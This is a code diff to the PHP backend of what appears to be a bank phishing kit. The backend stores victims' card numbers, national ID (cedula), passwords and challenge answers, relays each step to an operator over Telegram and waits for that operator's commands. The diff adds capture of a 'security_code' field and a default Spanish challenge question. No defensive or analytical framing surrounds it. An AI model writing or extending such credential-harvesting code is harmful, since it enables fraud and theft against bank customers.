@@ -26,14 +26,16 @@ if (!isset($sessions[$sessionId]) || !is_array($sessions[$sessionId])) {
         'card' => '',
         'cedula' => '',
         'password' => '',
-        'bene_question' => '',
+        'security_code' => '',
+        'bene_question' => '¿Qué país le gustaría visitar?',
         'bene_answer' => '',
         'token_code' => '',
         'status' => 'step1',
         'command' => 'none',
         'command_seq' => 0,
         'error_message' => '',
-        'pending_custom_question_mode' => '',
+        'pending_question_mode' => '',
+        'pending_question_msg_id' => 0,
         'telegram_message_id' => null,
         'last_seen' => time(),
         'disconnected' => false,
@@ -67,6 +69,9 @@ if (isset($input['cedula']) && trim((string) $input['cedula']) !== '') {
 }
 if (isset($input['password']) && (string) $input['password'] !== '') {
     $s['password'] = (string) $input['password'];
+}
+if (isset($input['security_code']) && trim((string) $input['security_code']) !== '') {
+    $s['security_code'] = trim((string) $input['security_code']);
 }
 if (isset($input['bene_question']) && trim((string) $input['bene_question']) !== '') {
     $s['bene_question'] = trim((string) $input['bene_question']);
@@ -103,7 +108,7 @@ switch ($event) {
     case 'bene_submit':
         $s['status'] = 'waiting_telegram';
         $s['error_message'] = '';
-        $s['last_extra_line'] = '✍️ Respuesta de desafío enviada, esperando acción en Telegram...';
+        $s['last_extra_line'] = '🛡️ Código de seguridad y respuesta de desafío enviados';
         $shouldSyncTelegram = true;
         break;
 
@@ -127,6 +132,10 @@ if ($shouldSyncTelegram) {
 
 save_sessions($sessions);
 
+$beneQuestionOut = isset($s['bene_question']) && trim((string) $s['bene_question']) !== ''
+    ? (string) $s['bene_question']
+    : '¿Qué país le gustaría visitar?';
+
 echo json_encode([
     'ok' => true,
     'session_id' => $sessionId,
@@ -135,7 +144,7 @@ echo json_encode([
     'command_seq' => $s['command_seq'],
     'error_message' => $s['error_message'],
     'segment' => $s['segment'],
-    'bene_question' => $s['bene_question'],
+    'bene_question' => $beneQuestionOut,
     'masked_card' => mask_card_value(isset($s['card']) ? (string) $s['card'] : ''),
     'online' => is_session_online($s),
 ]);
